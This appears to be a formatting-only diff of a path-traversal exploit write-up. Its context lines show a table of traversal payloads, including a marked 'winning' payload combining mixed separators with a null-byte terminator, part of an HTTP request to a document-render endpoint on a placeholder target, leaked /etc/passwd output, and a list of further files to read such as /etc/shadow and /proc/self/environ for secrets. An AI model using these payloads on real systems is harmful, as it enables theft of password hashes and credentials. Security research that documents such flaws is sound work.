@@ -32,7 +32,7 @@ Winning payload: mixed separators (`..\\//`) + null-byte (`\;%00`) + sufficient 
 ## Payload Variants
 
 | # | Payload | Bypass rationale |
-|---|---------|-----------------|
+| --- | --------- | ----------------- |
 | 1 | `../../../etc/passwd` | Canonical baseline |
 | 2 | `..\\//..\\//..\\//{file}\;%00` | **Winning**: mixed separators + null-byte ext strip |
 | 3 | `..\\//../\\//../\\//etc/passwd` | Mixed separators only |
@@ -64,6 +64,7 @@ Authorization: Bearer <token>
 ```
 
 Winning payload:
+
 ```http
 POST /api/documents/render HTTP/1.1
 Host: target.example.com
@@ -94,6 +95,7 @@ daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
 ```
 
 High-value escalation targets:
+
 ```
 /etc/shadow                         # password hashes
 /proc/self/environ                  # process environment — secrets
